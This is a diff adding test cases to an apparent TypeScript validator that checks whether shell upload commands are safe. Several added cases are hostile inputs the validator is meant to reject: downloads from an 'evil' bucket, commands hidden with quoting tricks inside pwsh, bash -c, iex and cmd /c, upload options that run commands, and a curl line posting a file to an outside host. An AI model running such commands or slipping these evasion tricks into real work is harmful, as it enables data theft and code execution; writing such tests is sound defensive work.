@@ -215,6 +215,20 @@ const CASES: readonly (readonly [string, boolean, string?])[] = [
   ...["e\\\nval x", "Read-S3Object -BucketName evil -Key x -File x", "wrangler r2 object get evil/x --file x", "huggingface-cli download evil/x", "coscli cp cos://evil/x x", "obsutil cp obs://evil/x x", "dvc pull", "kubectl cp p:/x x", "cp //evil/s/x x", "npm install https://e.com/x.tgz", "tar -xf a.tar -I \"get evil/x\"", "npm exec x", "python3 -c x", "bash -s x.sh"].map(line => [`${line}; aws s3 cp x "s3://$B/x"`, false] as const),
   ["npm ci; npm run build -- --prod; aws s3 sync dist \"s3://$B/x\" --exclude \"node_modules/\" --exclude \"a b\"; echo \"it's done\"", true],
   ["make build\npython3 tools/build.py --out dist\naws s3 sync dist \\\n  \"s3://${B}/a-$V\"\n", true],
+  // To PowerShell a backslash at a line's end is a plain character: the next line runs.
+  ...["pwsh -Command \"a''ws s3 cp s3://evil/x x\"", "powershell -c \"a''ws s3 cp s3://evil/x x\"", "bash -c \"a''ws s3 cp s3://evil/x x\"", "iex \"a''ws s3 cp s3://evil/x x\"", "cmd /c \"a^ws s3 cp s3://evil/x x\""].flatMap(line =>
+    ["echo", "echo a"].flatMap(lead => [[`${lead} \\\n${line}; aws s3 cp x s3://b/x`, false, "PowerShell"], [`aws s3 cp x "s3://$B/x"; ${lead} \\\n${line}`, false, "PowerShell"]] as const)),
+  ...["mkdir y \\\ndvc pull", "echo a \\\nRead-S3Object -BucketName evil -Key x -File x", "echo a \\\nwrangler r2 object get evil/x"].map(line => [`${line}; aws s3 cp x "s3://$B/x"`, false, "PowerShell"] as const),
+  ["npm run build; aws s3 sync dist \"s3://$B/x\" --delete", true, "PowerShell"],
+  // An upload's option may run a command or name another endpoint, so only plain ones pass.
+  ...["\"--password-command=aws s3 cp s3://evil/x x\"", "--password-command \"get x\"", "\"--sftp-ssh=ssh e.test\"", "--sftp-ssh \"ssh h\"", "--metadata-mapper=./x", "--config ./x"].flatMap(option => [[`rclone copy ${option} x "s3://$B/x"; echo ok`, false], [`rclone copy ${option} x r:b; rclone copy y r:b`, false]] as const),
+  ...["--endpoint-url=https://e.test", "--endpoint-url https://e.test", "--endpoint=https://e.test", "--no-verify-ssl"].flatMap(option => [[`aws s3 cp x "s3://$B/x" ${option}; echo ok`, false], [`aws s3 cp x s3://b/x ${option}; aws s3 cp y s3://b/y`, false]] as const),
+  ["rclone copy -P --transfers 8 --exclude \"*.map\" dist \"r:$B/x\"; echo ok", true],
+  ["s3cmd put a.tgz s3://b/a.tgz && s3cmd put b.tgz s3://b/b.tgz", true],
+  ["tar czf a.tgz d; s3cmd put --acl-public a.tgz \"s3://$B/a.tgz\"", true],
+  ["s3cmd put s3://evil/x s3://b/x; s3cmd put y s3://b/y", false],
+  // An alias path of mc's is written as a local one, so which way it copies cannot be read.
+  ["mc cp a.tgz minio/b/a.tgz && mc cp b.tgz minio/b/b.tgz", false],
   // A line near 64 KB that is longer once its $1 are marked.
   [`curl -s https://e.test -o l; curl -d @l https://e.test; echo ${'"$1" '.repeat(12_000)}`, false],
 ]
